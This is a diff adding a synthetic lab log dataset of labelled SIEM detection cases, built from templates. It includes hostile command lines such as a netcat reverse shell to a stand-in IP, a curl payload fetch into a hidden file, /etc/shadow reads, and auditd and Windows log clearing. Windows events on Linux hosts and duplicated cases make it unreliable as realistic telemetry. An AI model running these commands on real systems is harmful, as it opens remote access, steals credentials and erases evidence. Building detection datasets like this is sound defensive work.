@@ -1,0 +1,397 @@
+# Dual-RAG SIEM project synthetic raw log dataset
+# Version: 2.0 | Generated: 2026-10-30 | Total Cases: 110
+# Mixed-source format: Linux syslog/audit, Windows Security/Sysmon, web, DNS, proxy and cloud audit
+# Synthetic lab data only; no real compromise, CVE, account, host or attacker is represented.
+# Reserved documentation IPs only: 198.51.100.0/24 and 203.0.113.0/24.
+# Gold labels are in the companion CSV; remove CASE/RULE_LABEL comment lines before feeding raw text to RAG.
+
+# CASE=CASE-001 | RULE_LABEL=LAB-001 | VARIANT=Baseline | SCENARIO=SSH Password Spray
+Oct 29 18:07:00 LINUX-APP-02 sshd[2140]: Failed password for invalid user admin from 203.0.113.77 port 51021 ssh2
+Oct 29 18:07:02 LINUX-APP-02 sshd[2140]: Failed password for root from 203.0.113.77 port 51022 ssh2
+Oct 29 18:07:04 LINUX-APP-02 sshd[2140]: Failed password for deploy from 203.0.113.77 port 51023 ssh2
+Oct 29 18:07:07 LINUX-APP-02 sshd[2140]: Accepted password for deploy from 203.0.113.77 port 51024 ssh2
+
+# CASE=CASE-002 | RULE_LABEL=LAB-002 | VARIANT=Burst | SCENARIO=SSH Password Spray
+Oct 29 18:14:00 WIN-CLIENT-03 sshd[2140]: Failed password for invalid user admin from 203.0.113.77 port 51021 ssh2
+Oct 29 18:14:02 WIN-CLIENT-03 sshd[2140]: Failed password for root from 203.0.113.77 port 51022 ssh2
+Oct 29 18:14:04 WIN-CLIENT-03 sshd[2140]: Failed password for deploy from 203.0.113.77 port 51023 ssh2
+Oct 29 18:14:07 WIN-CLIENT-03 sshd[2140]: Accepted password for deploy from 203.0.113.77 port 51024 ssh2
+
+# CASE=CASE-003 | RULE_LABEL=LAB-003 | VARIANT=Off-hours | SCENARIO=SSH Password Spray
+Oct 29 18:21:00 WIN-SRV-04 sshd[2140]: Failed password for invalid user admin from 203.0.113.77 port 51021 ssh2
+Oct 29 18:21:02 WIN-SRV-04 sshd[2140]: Failed password for root from 203.0.113.77 port 51022 ssh2
+Oct 29 18:21:04 WIN-SRV-04 sshd[2140]: Failed password for deploy from 203.0.113.77 port 51023 ssh2
+Oct 29 18:21:07 WIN-SRV-04 sshd[2140]: Accepted password for deploy from 203.0.113.77 port 51024 ssh2
+
+# CASE=CASE-004 | RULE_LABEL=LAB-004 | VARIANT=Cross-source | SCENARIO=SSH Password Spray
+Oct 29 18:28:00 CLOUD-CTRL-01 sshd[2140]: Failed password for invalid user admin from 203.0.113.77 port 51021 ssh2
+Oct 29 18:28:02 CLOUD-CTRL-01 sshd[2140]: Failed password for root from 203.0.113.77 port 51022 ssh2
+Oct 29 18:28:04 CLOUD-CTRL-01 sshd[2140]: Failed password for deploy from 203.0.113.77 port 51023 ssh2
+Oct 29 18:28:07 CLOUD-CTRL-01 sshd[2140]: Accepted password for deploy from 203.0.113.77 port 51024 ssh2
+
+# CASE=CASE-005 | RULE_LABEL=LAB-005 | VARIANT=Baseline | SCENARIO=Successful SSH Login After Failure Burst
+2026-10-29T18:35:00+00:00 LINUX-WEB-01 LAB-SYNTHETIC source="Linux auth.log" user="analyst" indicators="Accepted password, Accepted publickey, Failed password" scenario="Successful SSH Login After Failure Burst"
+
+# CASE=CASE-006 | RULE_LABEL=LAB-006 | VARIANT=Burst | SCENARIO=Successful SSH Login After Failure Burst
+2026-10-29T18:42:00+00:00 LINUX-APP-02 LAB-SYNTHETIC source="Linux auth.log" user="deploy" indicators="Accepted password, Accepted publickey, Failed password" scenario="Successful SSH Login After Failure Burst"
+
+# CASE=CASE-007 | RULE_LABEL=LAB-007 | VARIANT=Off-hours | SCENARIO=Successful SSH Login After Failure Burst
+2026-10-29T18:49:00+00:00 WIN-CLIENT-03 LAB-SYNTHETIC source="Linux auth.log" user="svc_backup" indicators="Accepted password, Accepted publickey, Failed password" scenario="Successful SSH Login After Failure Burst"
+
+# CASE=CASE-008 | RULE_LABEL=LAB-008 | VARIANT=Cross-source | SCENARIO=Successful SSH Login After Failure Burst
+2026-10-29T18:56:00+00:00 WIN-SRV-04 LAB-SYNTHETIC source="Linux auth.log" user="helpdesk" indicators="Accepted password, Accepted publickey, Failed password" scenario="Successful SSH Login After Failure Burst"
+
+# CASE=CASE-009 | RULE_LABEL=LAB-009 | VARIANT=Baseline | SCENARIO=Direct Root SSH Login
+2026-10-29T19:03:00+00:00 CLOUD-CTRL-01 LAB-SYNTHETIC source="Linux auth.log" user="admin" indicators="Accepted password for root, Accepted publickey for root" scenario="Direct Root SSH Login"
+
+# CASE=CASE-010 | RULE_LABEL=LAB-010 | VARIANT=Burst | SCENARIO=Direct Root SSH Login
+2026-10-29T19:10:00+00:00 LINUX-WEB-01 LAB-SYNTHETIC source="Linux auth.log" user="analyst" indicators="Accepted password for root, Accepted publickey for root" scenario="Direct Root SSH Login"
+
+# CASE=CASE-011 | RULE_LABEL=LAB-011 | VARIANT=Off-hours | SCENARIO=Direct Root SSH Login
+2026-10-29T19:17:00+00:00 LINUX-APP-02 LAB-SYNTHETIC source="Linux auth.log" user="deploy" indicators="Accepted password for root, Accepted publickey for root" scenario="Direct Root SSH Login"
+
+# CASE=CASE-012 | RULE_LABEL=LAB-012 | VARIANT=Cross-source | SCENARIO=Direct Root SSH Login
+2026-10-29T19:24:00+00:00 WIN-CLIENT-03 LAB-SYNTHETIC source="Linux auth.log" user="svc_backup" indicators="Accepted password for root, Accepted publickey for root" scenario="Direct Root SSH Login"
+
+# CASE=CASE-013 | RULE_LABEL=LAB-013 | VARIANT=Baseline | SCENARIO=Unexpected sudo Privilege Use
+2026-10-29T19:31:00+00:00 WIN-SRV-04 sudo: helpdesk : TTY=pts/1 ; PWD=/var/tmp ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow
+
+# CASE=CASE-014 | RULE_LABEL=LAB-014 | VARIANT=Burst | SCENARIO=Unexpected sudo Privilege Use
+2026-10-29T19:38:00+00:00 CLOUD-CTRL-01 sudo: admin : TTY=pts/1 ; PWD=/var/tmp ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow
+
+# CASE=CASE-015 | RULE_LABEL=LAB-015 | VARIANT=Off-hours | SCENARIO=Unexpected sudo Privilege Use
+2026-10-29T19:45:00+00:00 LINUX-WEB-01 sudo: analyst : TTY=pts/1 ; PWD=/var/tmp ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow
+
+# CASE=CASE-016 | RULE_LABEL=LAB-016 | VARIANT=Cross-source | SCENARIO=Unexpected sudo Privilege Use
+2026-10-29T19:52:00+00:00 LINUX-APP-02 sudo: deploy : TTY=pts/1 ; PWD=/var/tmp ; USER=root ; COMMAND=/usr/bin/cat /etc/shadow
+
+# CASE=CASE-017 | RULE_LABEL=LAB-017 | VARIANT=Baseline | SCENARIO=New Linux Account Created
+2026-10-29T19:59:00+00:00 WIN-CLIENT-03 useradd[3011]: new user: name=svc-audit, UID=1108, GID=1108, home=/home/svc-audit, shell=/bin/bash
+
+# CASE=CASE-018 | RULE_LABEL=LAB-018 | VARIANT=Burst | SCENARIO=New Linux Account Created
+2026-10-29T20:06:00+00:00 LINUX-SRV-04 useradd[3011]: new user: name=svc-audit, UID=1108, GID=1108, home=/home/svc-audit, shell=/bin/bash
+
+# CASE=CASE-019 | RULE_LABEL=LAB-019 | VARIANT=Off-hours | SCENARIO=New Linux Account Created
+2026-10-29T20:13:00+00:00 CLOUD-CTRL-01 useradd[3011]: new user: name=svc-audit, UID=1108, GID=1108, home=/home/svc-audit, shell=/bin/bash
+
+# CASE=CASE-020 | RULE_LABEL=LAB-020 | VARIANT=Cross-source | SCENARIO=New Linux Account Created
+2026-10-29T20:20:00+00:00 LINUX-WEB-01 useradd[3011]: new user: name=svc-audit, UID=1108, GID=1108, home=/home/svc-audit, shell=/bin/bash
+
+# CASE=CASE-021 | RULE_LABEL=LAB-021 | VARIANT=Baseline | SCENARIO=SSH Authorized Keys Modified
+2026-10-29T20:27:00+00:00 LINUX-APP-02 LAB-SYNTHETIC source="Linux audit" user="deploy" indicators="authorized_keys, publickey, ssh key" scenario="SSH Authorized Keys Modified"
+
+# CASE=CASE-022 | RULE_LABEL=LAB-022 | VARIANT=Burst | SCENARIO=SSH Authorized Keys Modified
+2026-10-29T20:34:00+00:00 WIN-CLIENT-03 LAB-SYNTHETIC source="Linux audit" user="svc_backup" indicators="authorized_keys, publickey, ssh key" scenario="SSH Authorized Keys Modified"
+
+# CASE=CASE-023 | RULE_LABEL=LAB-023 | VARIANT=Off-hours | SCENARIO=SSH Authorized Keys Modified
+2026-10-29T20:41:00+00:00 WIN-SRV-04 LAB-SYNTHETIC source="Linux audit" user="helpdesk" indicators="authorized_keys, publickey, ssh key" scenario="SSH Authorized Keys Modified"
+
+# CASE=CASE-024 | RULE_LABEL=LAB-024 | VARIANT=Cross-source | SCENARIO=SSH Authorized Keys Modified
+2026-10-29T20:48:00+00:00 CLOUD-CTRL-01 LAB-SYNTHETIC source="Linux audit" user="admin" indicators="authorized_keys, publickey, ssh key" scenario="SSH Authorized Keys Modified"
+
+# CASE=CASE-025 | RULE_LABEL=LAB-025 | VARIANT=Baseline | SCENARIO=Cron Job Persistence
+2026-10-29T20:55:00+00:00 LINUX-WEB-01 crontab[3110]: (root) REPLACE (root)
+2026-10-29T20:55:00+00:00 LINUX-WEB-01 CRON[3112]: (root) CMD (curl -fsS http://198.51.100.25/job.sh -o /tmp/.job.sh)
+
+# CASE=CASE-026 | RULE_LABEL=LAB-026 | VARIANT=Burst | SCENARIO=Cron Job Persistence
+2026-10-29T21:02:00+00:00 LINUX-APP-02 crontab[3110]: (root) REPLACE (root)
+2026-10-29T21:02:00+00:00 LINUX-APP-02 CRON[3112]: (root) CMD (curl -fsS http://198.51.100.25/job.sh -o /tmp/.job.sh)
+
+# CASE=CASE-027 | RULE_LABEL=LAB-027 | VARIANT=Off-hours | SCENARIO=Cron Job Persistence
+2026-10-29T21:09:00+00:00 WIN-CLIENT-03 crontab[3110]: (root) REPLACE (root)
+2026-10-29T21:09:00+00:00 WIN-CLIENT-03 CRON[3112]: (root) CMD (curl -fsS http://198.51.100.25/job.sh -o /tmp/.job.sh)
+
+# CASE=CASE-028 | RULE_LABEL=LAB-028 | VARIANT=Cross-source | SCENARIO=Cron Job Persistence
+2026-10-29T21:16:00+00:00 WIN-SRV-04 crontab[3110]: (root) REPLACE (root)
+2026-10-29T21:16:00+00:00 WIN-SRV-04 CRON[3112]: (root) CMD (curl -fsS http://198.51.100.25/job.sh -o /tmp/.job.sh)
+
+# CASE=CASE-029 | RULE_LABEL=LAB-029 | VARIANT=Baseline | SCENARIO=Systemd Service Persistence
+2026-10-29T21:23:00+00:00 CLOUD-CTRL-01 systemd[1]: Created symlink /etc/systemd/system/multi-user.target.wants/lab-update.service
+2026-10-29T21:23:00+00:00 CLOUD-CTRL-01 systemd[1]: Started lab-update.service - Lab Update Service.
+
+# CASE=CASE-030 | RULE_LABEL=LAB-030 | VARIANT=Burst | SCENARIO=Systemd Service Persistence
+2026-10-29T21:30:00+00:00 LINUX-WEB-01 systemd[1]: Created symlink /etc/systemd/system/multi-user.target.wants/lab-update.service
+2026-10-29T21:30:00+00:00 LINUX-WEB-01 systemd[1]: Started lab-update.service - Lab Update Service.
+
+# CASE=CASE-031 | RULE_LABEL=LAB-031 | VARIANT=Off-hours | SCENARIO=Systemd Service Persistence
+2026-10-29T21:37:00+00:00 LINUX-APP-02 systemd[1]: Created symlink /etc/systemd/system/multi-user.target.wants/lab-update.service
+2026-10-29T21:37:00+00:00 LINUX-APP-02 systemd[1]: Started lab-update.service - Lab Update Service.
+
+# CASE=CASE-032 | RULE_LABEL=LAB-032 | VARIANT=Cross-source | SCENARIO=Systemd Service Persistence
+2026-10-29T21:44:00+00:00 WIN-CLIENT-03 systemd[1]: Created symlink /etc/systemd/system/multi-user.target.wants/lab-update.service
+2026-10-29T21:44:00+00:00 WIN-CLIENT-03 systemd[1]: Started lab-update.service - Lab Update Service.
+
+# CASE=CASE-033 | RULE_LABEL=LAB-033 | VARIANT=Baseline | SCENARIO=Linux Audit Logging Disabled
+2026-10-29T21:51:00+00:00 WIN-SRV-04 auditd[1]: The audit daemon is suspending logging.
+2026-10-29T21:51:00+00:00 WIN-SRV-04 sudo: helpdesk : COMMAND=/usr/sbin/service auditd stop
+
+# CASE=CASE-034 | RULE_LABEL=LAB-034 | VARIANT=Burst | SCENARIO=Linux Audit Logging Disabled
+2026-10-29T21:58:00+00:00 CLOUD-CTRL-01 auditd[1]: The audit daemon is suspending logging.
+2026-10-29T21:58:00+00:00 CLOUD-CTRL-01 sudo: admin : COMMAND=/usr/sbin/service auditd stop
+
+# CASE=CASE-035 | RULE_LABEL=LAB-035 | VARIANT=Off-hours | SCENARIO=Linux Audit Logging Disabled
+2026-10-29T22:05:00+00:00 LINUX-WEB-01 auditd[1]: The audit daemon is suspending logging.
+2026-10-29T22:05:00+00:00 LINUX-WEB-01 sudo: analyst : COMMAND=/usr/sbin/service auditd stop
+
+# CASE=CASE-036 | RULE_LABEL=LAB-036 | VARIANT=Cross-source | SCENARIO=Linux Audit Logging Disabled
+2026-10-29T22:12:00+00:00 LINUX-APP-02 auditd[1]: The audit daemon is suspending logging.
+2026-10-29T22:12:00+00:00 LINUX-APP-02 sudo: deploy : COMMAND=/usr/sbin/service auditd stop
+
+# CASE=CASE-037 | RULE_LABEL=LAB-037 | VARIANT=Baseline | SCENARIO=Linux Reverse Shell Indicator
+2026-10-29T22:19:00+00:00 WIN-CLIENT-03 audit: EXECVE exe="/bin/bash" argv="bash -i -c nc 198.51.100.25 4444 -e /bin/bash"
+
+# CASE=CASE-038 | RULE_LABEL=LAB-038 | VARIANT=Burst | SCENARIO=Linux Reverse Shell Indicator
+2026-10-29T22:26:00+00:00 WIN-SRV-04 audit: EXECVE exe="/bin/bash" argv="bash -i -c nc 198.51.100.25 4444 -e /bin/bash"
+
+# CASE=CASE-039 | RULE_LABEL=LAB-039 | VARIANT=Off-hours | SCENARIO=Linux Reverse Shell Indicator
+2026-10-29T22:33:00+00:00 CLOUD-CTRL-01 audit: EXECVE exe="/bin/bash" argv="bash -i -c nc 198.51.100.25 4444 -e /bin/bash"
+
+# CASE=CASE-040 | RULE_LABEL=LAB-040 | VARIANT=Cross-source | SCENARIO=Linux Reverse Shell Indicator
+2026-10-29T22:40:00+00:00 LINUX-WEB-01 audit: EXECVE exe="/bin/bash" argv="bash -i -c nc 198.51.100.25 4444 -e /bin/bash"
+
+# CASE=CASE-041 | RULE_LABEL=LAB-041 | VARIANT=Baseline | SCENARIO=Encoded PowerShell Execution
+2026-10-29T22:47:00+00:00 LINUX-APP-02 Sysmon EventID=1 Image="C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" User="LAB\deploy" CommandLine="powershell.exe -NoProfile -EncodedCommand SQBFAFgA..." ParentImage="C:\Windows\System32\cmd.exe"
+
+# CASE=CASE-042 | RULE_LABEL=LAB-042 | VARIANT=Burst | SCENARIO=Encoded PowerShell Execution
+2026-10-29T22:54:00+00:00 WIN-CLIENT-03 Sysmon EventID=1 Image="C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" User="LAB\svc_backup" CommandLine="powershell.exe -NoProfile -EncodedCommand SQBFAFgA..." ParentImage="C:\Windows\System32\cmd.exe"
+
+# CASE=CASE-043 | RULE_LABEL=LAB-043 | VARIANT=Off-hours | SCENARIO=Encoded PowerShell Execution
+2026-10-29T23:01:00+00:00 WIN-SRV-04 Sysmon EventID=1 Image="C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" User="LAB\helpdesk" CommandLine="powershell.exe -NoProfile -EncodedCommand SQBFAFgA..." ParentImage="C:\Windows\System32\cmd.exe"
+
+# CASE=CASE-044 | RULE_LABEL=LAB-044 | VARIANT=Cross-source | SCENARIO=Encoded PowerShell Execution
+2026-10-29T23:08:00+00:00 CLOUD-CTRL-01 Sysmon EventID=1 Image="C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" User="LAB\admin" CommandLine="powershell.exe -NoProfile -EncodedCommand SQBFAFgA..." ParentImage="C:\Windows\System32\cmd.exe"
+
+# CASE=CASE-045 | RULE_LABEL=LAB-045 | VARIANT=Baseline | SCENARIO=PowerShell Remote Download
+2026-10-29T23:15:00+00:00 LINUX-WEB-01 Sysmon EventID=1 Image="C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" User="LAB\analyst" CommandLine="powershell.exe -NoProfile -EncodedCommand SQBFAFgA..." ParentImage="C:\Windows\System32\cmd.exe"
+
+# CASE=CASE-046 | RULE_LABEL=LAB-046 | VARIANT=Burst | SCENARIO=PowerShell Remote Download
+2026-10-29T23:22:00+00:00 LINUX-APP-02 Sysmon EventID=1 Image="C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" User="LAB\deploy" CommandLine="powershell.exe -NoProfile -EncodedCommand SQBFAFgA..." ParentImage="C:\Windows\System32\cmd.exe"
+
+# CASE=CASE-047 | RULE_LABEL=LAB-047 | VARIANT=Off-hours | SCENARIO=PowerShell Remote Download
+2026-10-29T23:29:00+00:00 WIN-CLIENT-03 Sysmon EventID=1 Image="C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" User="LAB\svc_backup" CommandLine="powershell.exe -NoProfile -EncodedCommand SQBFAFgA..." ParentImage="C:\Windows\System32\cmd.exe"
+
+# CASE=CASE-048 | RULE_LABEL=LAB-048 | VARIANT=Cross-source | SCENARIO=PowerShell Remote Download
+2026-10-29T23:36:00+00:00 WIN-SRV-04 Sysmon EventID=1 Image="C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" User="LAB\helpdesk" CommandLine="powershell.exe -NoProfile -EncodedCommand SQBFAFgA..." ParentImage="C:\Windows\System32\cmd.exe"
+
+# CASE=CASE-049 | RULE_LABEL=LAB-049 | VARIANT=Baseline | SCENARIO=Windows Service Installed
+2026-10-29T23:43:00+00:00 CLOUD-CTRL-01 Microsoft-Windows-System EventID=7045 ServiceName="LabTelemetrySvc" ImagePath="C:\ProgramData\Lab\telemetry.exe" StartType=auto AccountName=LocalSystem
+2026-10-29T23:43:00+00:00 CLOUD-CTRL-01 Sysmon EventID=1 Image="C:\Windows\System32\sc.exe" CommandLine="sc.exe create LabTelemetrySvc binPath= C:\ProgramData\Lab\telemetry.exe"
+
+# CASE=CASE-050 | RULE_LABEL=LAB-050 | VARIANT=Burst | SCENARIO=Windows Service Installed
+2026-10-29T23:50:00+00:00 LINUX-WEB-01 Microsoft-Windows-System EventID=7045 ServiceName="LabTelemetrySvc" ImagePath="C:\ProgramData\Lab\telemetry.exe" StartType=auto AccountName=LocalSystem
+2026-10-29T23:50:00+00:00 LINUX-WEB-01 Sysmon EventID=1 Image="C:\Windows\System32\sc.exe" CommandLine="sc.exe create LabTelemetrySvc binPath= C:\ProgramData\Lab\telemetry.exe"
+
+# CASE=CASE-051 | RULE_LABEL=LAB-051 | VARIANT=Off-hours | SCENARIO=Windows Service Installed
+2026-10-29T23:57:00+00:00 LINUX-APP-02 Microsoft-Windows-System EventID=7045 ServiceName="LabTelemetrySvc" ImagePath="C:\ProgramData\Lab\telemetry.exe" StartType=auto AccountName=LocalSystem
+2026-10-29T23:57:00+00:00 LINUX-APP-02 Sysmon EventID=1 Image="C:\Windows\System32\sc.exe" CommandLine="sc.exe create LabTelemetrySvc binPath= C:\ProgramData\Lab\telemetry.exe"
+
+# CASE=CASE-052 | RULE_LABEL=LAB-052 | VARIANT=Cross-source | SCENARIO=Windows Service Installed
+2026-10-30T00:04:00+00:00 WIN-CLIENT-03 Microsoft-Windows-System EventID=7045 ServiceName="LabTelemetrySvc" ImagePath="C:\ProgramData\Lab\telemetry.exe" StartType=auto AccountName=LocalSystem
+2026-10-30T00:04:00+00:00 WIN-CLIENT-03 Sysmon EventID=1 Image="C:\Windows\System32\sc.exe" CommandLine="sc.exe create LabTelemetrySvc binPath= C:\ProgramData\Lab\telemetry.exe"
+
+# CASE=CASE-053 | RULE_LABEL=LAB-053 | VARIANT=Baseline | SCENARIO=Windows Scheduled Task Created
+2026-10-30T00:11:00+00:00 WIN-SRV-04 Security EventID=4698 TaskName="\Lab\TelemetryCheck" SubjectUserName="helpdesk" TaskContent="cmd.exe /c C:\ProgramData\Lab\check.cmd"
+
+# CASE=CASE-054 | RULE_LABEL=LAB-054 | VARIANT=Burst | SCENARIO=Windows Scheduled Task Created
+2026-10-30T00:18:00+00:00 CLOUD-CTRL-01 Security EventID=4698 TaskName="\Lab\TelemetryCheck" SubjectUserName="admin" TaskContent="cmd.exe /c C:\ProgramData\Lab\check.cmd"
+
+# CASE=CASE-055 | RULE_LABEL=LAB-055 | VARIANT=Off-hours | SCENARIO=Windows Scheduled Task Created
+2026-10-30T00:25:00+00:00 LINUX-WEB-01 Security EventID=4698 TaskName="\Lab\TelemetryCheck" SubjectUserName="analyst" TaskContent="cmd.exe /c C:\ProgramData\Lab\check.cmd"
+
+# CASE=CASE-056 | RULE_LABEL=LAB-056 | VARIANT=Cross-source | SCENARIO=Windows Scheduled Task Created
+2026-10-30T00:32:00+00:00 LINUX-APP-02 Security EventID=4698 TaskName="\Lab\TelemetryCheck" SubjectUserName="deploy" TaskContent="cmd.exe /c C:\ProgramData\Lab\check.cmd"
+
+# CASE=CASE-057 | RULE_LABEL=LAB-057 | VARIANT=Baseline | SCENARIO=LSASS Memory Access
+2026-10-30T00:39:00+00:00 WIN-CLIENT-03 Sysmon EventID=10 SourceImage="C:\ProgramData\Lab\diag.exe" TargetImage="C:\Windows\System32\lsass.exe" GrantedAccess="0x1010" CallTrace="LAB_TEST_ONLY"
+
+# CASE=CASE-058 | RULE_LABEL=LAB-058 | VARIANT=Burst | SCENARIO=LSASS Memory Access
+2026-10-30T00:46:00+00:00 WIN-SRV-04 Sysmon EventID=10 SourceImage="C:\ProgramData\Lab\diag.exe" TargetImage="C:\Windows\System32\lsass.exe" GrantedAccess="0x1010" CallTrace="LAB_TEST_ONLY"
+
+# CASE=CASE-059 | RULE_LABEL=LAB-059 | VARIANT=Off-hours | SCENARIO=LSASS Memory Access
+2026-10-30T00:53:00+00:00 CLOUD-CTRL-01 Sysmon EventID=10 SourceImage="C:\ProgramData\Lab\diag.exe" TargetImage="C:\Windows\System32\lsass.exe" GrantedAccess="0x1010" CallTrace="LAB_TEST_ONLY"
+
+# CASE=CASE-060 | RULE_LABEL=LAB-060 | VARIANT=Cross-source | SCENARIO=LSASS Memory Access
+2026-10-30T01:00:00+00:00 LINUX-WEB-01 Sysmon EventID=10 SourceImage="C:\ProgramData\Lab\diag.exe" TargetImage="C:\Windows\System32\lsass.exe" GrantedAccess="0x1010" CallTrace="LAB_TEST_ONLY"
+
+# CASE=CASE-061 | RULE_LABEL=LAB-061 | VARIANT=Baseline | SCENARIO=Windows Security Log Cleared
+2026-10-30T01:07:00+00:00 LINUX-APP-02 Security EventID=1102 SubjectUserName="deploy" SubjectDomainName="LAB"
+2026-10-30T01:07:00+00:00 LINUX-APP-02 Sysmon EventID=1 Image="C:\Windows\System32\wevtutil.exe" CommandLine="wevtutil cl Security"
+
+# CASE=CASE-062 | RULE_LABEL=LAB-062 | VARIANT=Burst | SCENARIO=Windows Security Log Cleared
+2026-10-30T01:14:00+00:00 WIN-CLIENT-03 Security EventID=1102 SubjectUserName="svc_backup" SubjectDomainName="LAB"
+2026-10-30T01:14:00+00:00 WIN-CLIENT-03 Sysmon EventID=1 Image="C:\Windows\System32\wevtutil.exe" CommandLine="wevtutil cl Security"
+
+# CASE=CASE-063 | RULE_LABEL=LAB-063 | VARIANT=Off-hours | SCENARIO=Windows Security Log Cleared
+2026-10-30T01:21:00+00:00 WIN-SRV-04 Security EventID=1102 SubjectUserName="helpdesk" SubjectDomainName="LAB"
+2026-10-30T01:21:00+00:00 WIN-SRV-04 Sysmon EventID=1 Image="C:\Windows\System32\wevtutil.exe" CommandLine="wevtutil cl Security"
+
+# CASE=CASE-064 | RULE_LABEL=LAB-064 | VARIANT=Cross-source | SCENARIO=Windows Security Log Cleared
+2026-10-30T01:28:00+00:00 CLOUD-CTRL-01 Security EventID=1102 SubjectUserName="admin" SubjectDomainName="LAB"
+2026-10-30T01:28:00+00:00 CLOUD-CTRL-01 Sysmon EventID=1 Image="C:\Windows\System32\wevtutil.exe" CommandLine="wevtutil cl Security"
+
+# CASE=CASE-065 | RULE_LABEL=LAB-065 | VARIANT=Baseline | SCENARIO=RDP Brute Force
+2026-10-30T01:35:00+00:00 LINUX-WEB-01 Security EventID=4625 LogonType=10 TargetUserName="analyst" IpAddress=203.0.113.77 Status=0xC000006D
+2026-10-30T01:35:03+00:00 LINUX-WEB-01 Security EventID=4625 LogonType=10 TargetUserName="administrator" IpAddress=203.0.113.77 Status=0xC000006A
+
+# CASE=CASE-066 | RULE_LABEL=LAB-066 | VARIANT=Burst | SCENARIO=RDP Brute Force
+2026-10-30T01:42:00+00:00 LINUX-APP-02 Security EventID=4625 LogonType=10 TargetUserName="deploy" IpAddress=203.0.113.77 Status=0xC000006D
+2026-10-30T01:42:03+00:00 LINUX-APP-02 Security EventID=4625 LogonType=10 TargetUserName="administrator" IpAddress=203.0.113.77 Status=0xC000006A
+
+# CASE=CASE-067 | RULE_LABEL=LAB-067 | VARIANT=Off-hours | SCENARIO=RDP Brute Force
+2026-10-30T01:49:00+00:00 WIN-CLIENT-03 Security EventID=4625 LogonType=10 TargetUserName="svc_backup" IpAddress=203.0.113.77 Status=0xC000006D
+2026-10-30T01:49:03+00:00 WIN-CLIENT-03 Security EventID=4625 LogonType=10 TargetUserName="administrator" IpAddress=203.0.113.77 Status=0xC000006A
+
+# CASE=CASE-068 | RULE_LABEL=LAB-068 | VARIANT=Cross-source | SCENARIO=RDP Brute Force
+2026-10-30T01:56:00+00:00 WIN-SRV-04 Security EventID=4625 LogonType=10 TargetUserName="helpdesk" IpAddress=203.0.113.77 Status=0xC000006D
+2026-10-30T01:56:03+00:00 WIN-SRV-04 Security EventID=4625 LogonType=10 TargetUserName="administrator" IpAddress=203.0.113.77 Status=0xC000006A
+
+# CASE=CASE-069 | RULE_LABEL=LAB-069 | VARIANT=Baseline | SCENARIO=WMI Remote Process Creation
+2026-10-30T02:03:00+00:00 CLOUD-CTRL-01 Sysmon EventID=1 Image="C:\Windows\System32\WmiPrvSE.exe" ParentImage="C:\Windows\System32\svchost.exe" CommandLine="WmiPrvSE.exe -Embedding"
+2026-10-30T02:03:00+00:00 CLOUD-CTRL-01 Security EventID=4688 NewProcessName="C:\Windows\System32\cmd.exe" ParentProcessName="WmiPrvSE.exe"
+
+# CASE=CASE-070 | RULE_LABEL=LAB-070 | VARIANT=Burst | SCENARIO=WMI Remote Process Creation
+2026-10-30T02:10:00+00:00 LINUX-WEB-01 Sysmon EventID=1 Image="C:\Windows\System32\WmiPrvSE.exe" ParentImage="C:\Windows\System32\svchost.exe" CommandLine="WmiPrvSE.exe -Embedding"
+2026-10-30T02:10:00+00:00 LINUX-WEB-01 Security EventID=4688 NewProcessName="C:\Windows\System32\cmd.exe" ParentProcessName="WmiPrvSE.exe"
+
+# CASE=CASE-071 | RULE_LABEL=LAB-071 | VARIANT=Off-hours | SCENARIO=WMI Remote Process Creation
+2026-10-30T02:17:00+00:00 LINUX-APP-02 Sysmon EventID=1 Image="C:\Windows\System32\WmiPrvSE.exe" ParentImage="C:\Windows\System32\svchost.exe" CommandLine="WmiPrvSE.exe -Embedding"
+2026-10-30T02:17:00+00:00 LINUX-APP-02 Security EventID=4688 NewProcessName="C:\Windows\System32\cmd.exe" ParentProcessName="WmiPrvSE.exe"
+
+# CASE=CASE-072 | RULE_LABEL=LAB-072 | VARIANT=Cross-source | SCENARIO=WMI Remote Process Creation
+2026-10-30T02:24:00+00:00 WIN-CLIENT-03 Sysmon EventID=1 Image="C:\Windows\System32\WmiPrvSE.exe" ParentImage="C:\Windows\System32\svchost.exe" CommandLine="WmiPrvSE.exe -Embedding"
+2026-10-30T02:24:00+00:00 WIN-CLIENT-03 Security EventID=4688 NewProcessName="C:\Windows\System32\cmd.exe" ParentProcessName="WmiPrvSE.exe"
+
+# CASE=CASE-073 | RULE_LABEL=LAB-073 | VARIANT=Baseline | SCENARIO=Office Spawns Script Interpreter
+2026-10-30T02:31:00+00:00 WIN-SRV-04 Sysmon EventID=1 Image="C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" ParentImage="C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE" CommandLine="powershell.exe -NoProfile -WindowStyle Hidden -File C:\Users\Public\lab.ps1"
+
+# CASE=CASE-074 | RULE_LABEL=LAB-074 | VARIANT=Burst | SCENARIO=Office Spawns Script Interpreter
+2026-10-30T02:38:00+00:00 CLOUD-CTRL-01 Sysmon EventID=1 Image="C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" ParentImage="C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE" CommandLine="powershell.exe -NoProfile -WindowStyle Hidden -File C:\Users\Public\lab.ps1"
+
+# CASE=CASE-075 | RULE_LABEL=LAB-075 | VARIANT=Off-hours | SCENARIO=Office Spawns Script Interpreter
+2026-10-30T02:45:00+00:00 LINUX-WEB-01 Sysmon EventID=1 Image="C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" ParentImage="C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE" CommandLine="powershell.exe -NoProfile -WindowStyle Hidden -File C:\Users\Public\lab.ps1"
+
+# CASE=CASE-076 | RULE_LABEL=LAB-076 | VARIANT=Cross-source | SCENARIO=Office Spawns Script Interpreter
